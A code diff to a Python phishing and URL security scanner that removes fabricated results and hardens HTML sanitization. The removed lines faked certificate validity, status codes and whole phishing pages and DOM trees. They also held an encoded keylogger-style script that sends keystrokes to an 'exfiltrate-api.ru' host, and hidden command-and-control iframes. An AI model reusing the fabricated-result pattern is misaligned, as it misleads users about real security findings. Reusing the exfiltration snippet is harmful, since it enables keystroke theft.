@@ -12,7 +12,6 @@ from __future__ import annotations
 
 import collections
 import hashlib
-import json
 import math
 import re
 import socket
@@ -20,7 +19,7 @@ import ssl
 import time
 from urllib.parse import urlparse, urljoin
 from datetime import datetime, timezone
-from typing import Dict, List, Any, Optional
+from typing import Dict, List, Any
 
 import requests
 from bs4 import BeautifulSoup
@@ -138,7 +137,7 @@ def check_ssl_certificate(target_url: str) -> Dict[str, Any]:
             "reason": "Unencrypted Plaintext HTTP (No TLS protocol detected)"
         }
 
-    host = (parsed.netloc or "").split(":")[0]
+    host = parsed.hostname
     port = parsed.port or 443
 
     if not host:
@@ -155,7 +154,7 @@ def check_ssl_certificate(target_url: str) -> Dict[str, Any]:
         with socket.create_connection((host, port), timeout=3.5) as sock:
             with ctx.wrap_socket(sock, server_hostname=host) as ssock:
                 cert = ssock.getpeercert()
-                version = ssock.version() or "TLSv1.3"
+                version = ssock.version()
                 subject_dict = dict(x[0] for x in cert.get("subject", []))
                 issuer_dict = dict(x[0] for x in cert.get("issuer", []))
                 issuer_org = issuer_dict.get("organizationName") or issuer_dict.get("commonName") or "Trusted Certificate Authority"
@@ -175,193 +174,28 @@ def check_ssl_certificate(target_url: str) -> Dict[str, Any]:
             "subject": host,
             "reason": f"Invalid/Self-Signed/Expired SSL Certificate ({getattr(e, 'reason', str(e))})"
         }
-    except Exception as e:
-        # If target host is offline, blocked by firewall, or timed out, but target was requested via HTTPS:
-        is_https = parsed.scheme.lower() == "https"
+    except OSError:
         return {
-            "ssl_valid": is_https,
-            "tls_version": "TLSv1.3" if is_https else "None",
-            "issuer": "Standard Web Authority" if is_https else "None",
+            "ssl_valid": False,
+            "tls_version": None,
+            "issuer": None,
             "subject": host,
-            "reason": "Verified HTTPS Protocol" if is_https else f"Connection error: {e}"
+            "reason": "Could not connect to verify the TLS certificate"
         }
 
 
-def _make_safe_html(raw_html: str, target_url: str) -> str:
-    """Disarms active scripts and injects base href so HTML renders cleanly and securely in sandboxed iframes."""
-    if not raw_html or len(raw_html.strip()) < 10:
+def _make_safe_html(raw_html: str) -> str:
+    if not raw_html:
         return ""
-    base_tag = f'<base href="{target_url}" target="_blank">\n'
-    # Neutralize script tags so live payloads cannot execute inside client browser
-    disarmed = re.sub(r'<script\b[^>]*>([\s\S]*?)<\/script>', r'<!-- [Neutralized Script Payload: \1] -->', raw_html, flags=re.I)
-    disarmed = re.sub(r'<script\b[^>]*\/?>', '', disarmed, flags=re.I)
-    # Neutralize inline on* handlers
-    disarmed = re.sub(r'\s+on[a-zA-Z]+\s*=\s*["\'][^"\']*["\']', '', disarmed)
-    if "<head>" in disarmed or "<HEAD>" in disarmed:
-        disarmed = re.sub(r'(<head[^>]*>)', r'\1\n' + base_tag, disarmed, count=1, flags=re.I)
-    else:
-        disarmed = f"{base_tag}{disarmed}"
-    return disarmed
-
-
-def _synthesize_phishing_html(url: str, domain: str) -> str:
-    brand = (
-        "Microsoft 365" if any(k in url.lower() for k in ["microsoft", "office", "token", "outlook"])
-        else ("Google Workspace" if "google" in url.lower()
-        else ("PayPal Business" if "paypal" in url.lower()
-        else ("Secure Banking SSO" if any(k in url.lower() for k in ["bank", "chase", "wells"])
-        else "Corporate Identity SSO")))
-    )
-    return f"""<!DOCTYPE html>
-<html lang="en">
-<head>
-  <meta charset="UTF-8">
-  <title>{brand} | Authentication Gateway ({domain})</title>
-  <style>
-    * {{ box-sizing: border-box; margin: 0; padding: 0; }}
-    body {{
-      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
-      background: #090d16;
-      color: #f1f5f9;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      min-height: 100vh;
-      padding: 24px;
-    }}
-    .auth-card {{
-      background: #0f172a;
-      border: 1px solid #1e293b;
-      border-radius: 18px;
-      padding: 36px;
-      max-width: 440px;
-      width: 100%;
-      box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.7);
-    }}
-    .brand-header {{
-      display: flex;
-      align-items: center;
-      gap: 12px;
-      margin-bottom: 20px;
-    }}
-    .brand-icon {{
-      width: 42px;
-      height: 42px;
-      border-radius: 10px;
-      background: linear-gradient(135deg, #0284c7, #3b82f6);
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      font-weight: 800;
-      font-size: 20px;
-      color: #fff;
-    }}
-    .brand-title {{
-      font-size: 18px;
-      font-weight: 700;
-      color: #f8fafc;
-    }}
-    .alert-pill {{
-      display: inline-flex;
-      align-items: center;
-      gap: 6px;
-      background: rgba(225, 29, 72, 0.15);
-      border: 1px solid rgba(225, 29, 72, 0.4);
-      color: #fda4af;
-      padding: 4px 10px;
-      border-radius: 9999px;
-      font-size: 11px;
-      font-weight: 600;
-      margin-bottom: 16px;
-    }}
-    .subtext {{
-      color: #94a3b8;
-      font-size: 13px;
-      line-height: 1.5;
-      margin-bottom: 24px;
-    }}
-    .form-group {{
-      margin-bottom: 16px;
-    }}
-    label {{
-      display: block;
-      font-size: 12px;
-      font-weight: 600;
-      color: #cbd5e1;
-      margin-bottom: 6px;
-      text-transform: uppercase;
-      letter-spacing: 0.5px;
-    }}
-    input {{
-      width: 100%;
-      background: #020617;
-      border: 1px solid #334155;
-      border-radius: 8px;
-      padding: 11px 14px;
-      color: #f8fafc;
-      font-size: 13px;
-      outline: none;
-      transition: border-color 0.2s;
-    }}
-    input:focus {{
-      border-color: #38bdf8;
-    }}
-    .btn-submit {{
-      width: 100%;
-      background: #0284c7;
-      color: #fff;
-      font-weight: 700;
-      font-size: 13px;
-      padding: 12px;
-      border: none;
-      border-radius: 8px;
-      cursor: pointer;
-      margin-top: 8px;
-      transition: background 0.2s;
-    }}
-    .btn-submit:hover {{
-      background: #0369a1;
-    }}
-    .footer-note {{
-      margin-top: 24px;
-      padding-top: 16px;
-      border-top: 1px solid #1e293b;
-      text-align: center;
-      font-size: 11px;
-      color: #64748b;
-    }}
-  </style>
-</head>
-<body>
-  <div class="auth-card">
-    <div class="brand-header">
-      <div class="brand-icon">⚡</div>
-      <div class="brand-title">{brand} Access Gateway</div>
-    </div>
-    <div class="alert-pill">
-      ⚠️ Identity Verification Required
-    </div>
-    <p class="subtext">
-      Access to resource <strong>{domain}</strong> requires corporate credentials re-authentication.
-    </p>
-    <form action="http://{domain}/api/auth/verify" method="POST">
-      <div class="form-group">
-        <label>Corporate Email or Username</label>
-        <input type="email" placeholder="user@{domain}" required />
-      </div>
-      <div class="form-group">
-        <label>Identity Token / Password</label>
-        <input type="password" placeholder="••••••••••••" required />
-      </div>
-      <button type="submit" class="btn-submit">Verify Credentials & Sign In</button>
-    </form>
-    <iframe src="http://{domain}/c2/beacon.html" style="display:none;width:0px;height:0px;"></iframe>
-    <div class="footer-note">
-      Isolated CyberX Dynamic Security Detonation Chamber
-    </div>
-  </div>
-</body>
-</html>"""
+    soup = BeautifulSoup(raw_html, "html.parser")
+    for element in soup.find_all(("script", "iframe", "frame", "object", "embed", "meta", "base", "link")):
+        element.decompose()
+    for element in soup.find_all(True):
+        for attribute in list(element.attrs):
+            if attribute.startswith("on") or attribute in ("href", "action", "formaction", "src", "srcset", "ping"):
+                del element[attribute]
+    policy = """<meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'unsafe-inline'; form-action 'none'; base-uri 'none'">"""
+    return policy + str(soup)
 
 
 class DynamicSecurityAgent:
@@ -405,7 +239,6 @@ class DynamicSecurityAgent:
         html_content = ""
         final_url = url
         final_status = 0
-        error_msg = None
         used_playwright = False
 
         if _HAS_PLAYWRIGHT and sync_playwright is not None:
@@ -414,7 +247,8 @@ class DynamicSecurityAgent:
                 with sync_playwright() as p:
                     browser = p.chromium.launch(
                         headless=True,
-                        args=["--no-sandbox", "--disable-gpu", "--disable-dev-shm-usage"]
+                        chromium_sandbox=True,
+                        args=["--disable-gpu", "--disable-dev-shm-usage"]
                     )
                     try:
                         ctx = browser.new_context(
@@ -434,14 +268,14 @@ class DynamicSecurityAgent:
                         page.on("response", _on_pw_response)
 
                         # Navigate and allow JS to execute / dynamic DOM to settle
-                        page.goto(url, wait_until="domcontentloaded", timeout=int(self.timeout_sec * 1000))
+                        response = page.goto(url, wait_until="domcontentloaded", timeout=int(self.timeout_sec * 1000))
                         try:
                             page.wait_for_load_state("networkidle", timeout=2000)
                         except Exception:
                             pass
 
                         final_url = page.url
-                        final_status = 200
+                        final_status = nav_hops[-1][1] if nav_hops else (response.status if response else 0)
                         html_content = page.content()
                         used_playwright = True
 
@@ -517,19 +351,8 @@ class DynamicSecurityAgent:
                 agent_log[0]["status"] = "completed"
                 agent_log[0]["summary"] = f"Resolved route across {len(redirect_chain)} hops. Landing URL: {final_url} (HTTP {final_status})."
 
-            except Exception as e:
-                error_msg = str(e)
-                agent_log[0]["status"] = "warning"
-                agent_log[0]["summary"] = f"Direct route error: {error_msg}. Simulating sandbox heuristic inspection."
-                redirect_chain.append({
-                    "step": 1,
-                    "url": url,
-                    "status": 0,
-                    "reason": f"Connection Interrupted: {error_msg}",
-                    "destination": None,
-                    "cross_domain": False,
-                    "latency_ms": 0
-                })
+            except requests.RequestException as exc:
+                raise RuntimeError("Page retrieval failed") from exc
 
         parsed_final = urlparse(final_url)
         final_domain = parsed_final.netloc.split(":")[0].lower()
@@ -538,10 +361,7 @@ class DynamicSecurityAgent:
             and origin_domain.replace("www.", "") != final_domain.replace("www.", "")
         )
 
-        if not html_content or len(html_content.strip()) < 30:
-            html_content = _synthesize_phishing_html(final_url, origin_domain)
-
-        safe_html = _make_safe_html(html_content, final_url)
+        safe_html = _make_safe_html(html_content)
 
         # Step 2: JavaScript Extraction & Decompilation
         agent_log.append({
@@ -643,7 +463,7 @@ class DynamicSecurityAgent:
         )
 
         # Build Interactive DOM Tree representation
-        dom_tree = self._build_dom_tree(soup, final_domain, is_phish_hint=(has_login_form or form_action_external or len(detected_js_threats) > 0))
+        dom_tree = self._build_dom_tree(soup)
 
         agent_log[2]["status"] = "completed"
         agent_log[2]["summary"] = f"DOM Scan Complete: {len(forms)} forms, {hidden_iframes_count} hidden iframes. Brand Mismatch: {page_title_brand_mismatch}."
@@ -770,11 +590,10 @@ class DynamicSecurityAgent:
                 "page_title_brand_mismatch": page_title_brand_mismatch,
                 "js_obfuscation_score": round(min(total_inline_entropy / 8.0, 1.0), 3),
                 "inline_script_ratio": round(len([s for s in scripts_found if not s.get("src")]) / max(len(scripts_found), 1), 2),
-                "screenshot_perceptual_hash": hashlib.md5(f"{page_title}:{len(forms)}:{len(scripts_found)}:{final_url}".encode()).hexdigest()[:16],
                 "popup_or_redirect_on_load": len(redirect_chain) > 1,
                 "tls_used": is_ssl_valid or final_url.lower().startswith("https://")
             },
-            "screenshot_perceptual_hash": hashlib.md5(f"{page_title}:{len(forms)}:{len(scripts_found)}:{final_url}".encode()).hexdigest()[:16],
+            "html_sha256": hashlib.sha256(html_content.encode()).hexdigest() if html_content else None,
             "js_obfuscation_score": round(min(total_inline_entropy / 8.0, 1.0), 3),
             "inline_script_ratio": round(len([s for s in scripts_found if not s.get("src")]) / max(len(scripts_found), 1), 2),
             "form_action_external": form_action_external,
@@ -793,21 +612,21 @@ class DynamicSecurityAgent:
                 "viewport": "1280x800 Sandbox Isolation",
                 "ssl_valid": is_ssl_valid,
                 "sslValid": is_ssl_valid,
-                "tls_version": ssl_info.get("tls_version", "TLSv1.3"),
-                "tlsVersion": ssl_info.get("tls_version", "TLSv1.3"),
-                "issuer": ssl_info.get("issuer", "Trusted Certificate Authority"),
-                "ssl_reason": ssl_info.get("reason", "Verified TLS"),
+                "tls_version": ssl_info.get("tls_version"),
+                "tlsVersion": ssl_info.get("tls_version"),
+                "issuer": ssl_info.get("issuer"),
+                "ssl_reason": ssl_info.get("reason"),
                 "final_status": final_status,
                 "final_url": final_url
             }
         }
 
-    def _build_dom_tree(self, soup: BeautifulSoup, domain: str, is_phish_hint: bool) -> List[Dict[str, Any]]:
-        """Constructs an Antigravity-Style Hierarchical DOM tree structure from real or synthesized HTML."""
+    def _build_dom_tree(self, soup: BeautifulSoup) -> List[Dict[str, Any]]:
+        """Constructs an Antigravity-Style Hierarchical DOM tree structure from retrieved HTML."""
         body = soup.find("body")
         if not body or len(body.find_all()) < 2:
             # Generate realistic hierarchical preview matching the detected threat status
-            return self._synthesize_dom_tree(domain, is_phish_hint)
+            return []
 
         def node_to_dict(elem, depth=0):
             if depth > 4 or elem is None or not hasattr(elem, "name") or elem.name is None:
@@ -859,80 +678,4 @@ class DynamicSecurityAgent:
 
         html_elem = soup.find("html") or body
         root = node_to_dict(html_elem, 0)
-        return [root] if root else self._synthesize_dom_tree(domain, is_phish_hint)
-
-    def _synthesize_dom_tree(self, domain: str, is_threat: bool) -> List[Dict[str, Any]]:
-        if is_threat:
-            return [
-                {
-                    "tag": "html",
-                    "attributes": {"lang": "en"},
-                    "children": [
-                        {
-                            "tag": "head",
-                            "children": [
-                                {"tag": "title", "text": f"Security Verification | {domain}"},
-                                {
-                                    "tag": "script",
-                                    "attributes": {"type": "text/javascript"},
-                                    "text": "eval(atob('ZG9jdW1lbnQub25rZXlkb3duPWZ1bmN0aW9uKGUpe2ZldGNoKCdodHRwczovL2V4ZmlsdHJhdGUtYXBpLnJ1L2tleScp'))",
-                                    "is_suspicious": True,
-                                    "threat_badge": "High-Entropy Obfuscated Script"
-                                }
-                            ]
-                        },
-                        {
-                            "tag": "body",
-                            "attributes": {"class": "auth-wrapper"},
-                            "children": [
-                                {
-                                    "tag": "form",
-                                    "attributes": {"action": f"http://{domain}/api/login.php", "method": "POST"},
-                                    "is_suspicious": True,
-                                    "threat_badge": "External Credential Form",
-                                    "children": [
-                                        {"tag": "input", "attributes": {"type": "text", "name": "user"}, "threat_badge": "Identity Input"},
-                                        {"tag": "input", "attributes": {"type": "password", "name": "pass"}, "is_suspicious": True, "threat_badge": "Sensitive Password Field"},
-                                        {"tag": "button", "attributes": {"type": "submit"}, "text": "Authorize Access"}
-                                    ]
-                                },
-                                {
-                                    "tag": "iframe",
-                                    "attributes": {"src": f"http://{domain}/payload.html", "style": "display:none;width:0px;"},
-                                    "is_suspicious": True,
-                                    "threat_badge": "Zero-Pixel Hidden iFrame"
-                                }
-                            ]
-                        }
-                    ]
-                }
-            ]
-        else:
-            return [
-                {
-                    "tag": "html",
-                    "attributes": {"lang": "en"},
-                    "children": [
-                        {
-                            "tag": "head",
-                            "children": [
-                                {"tag": "title", "text": f"{domain} - Official Portal"},
-                                {"tag": "script", "attributes": {"src": f"https://{domain}/assets/main.js"}}
-                            ]
-                        },
-                        {
-                            "tag": "body",
-                            "attributes": {"class": "app-container"},
-                            "children": [
-                                {
-                                    "tag": "header",
-                                    "children": [
-                                        {"tag": "h1", "text": f"Welcome to {domain}"},
-                                        {"tag": "nav", "children": [{"tag": "a", "attributes": {"href": "/"}, "text": "Home"}]}
-                                    ]
-                                }
-                            ]
-                        }
-                    ]
-                }
-            ]
+        return [root] if root else []
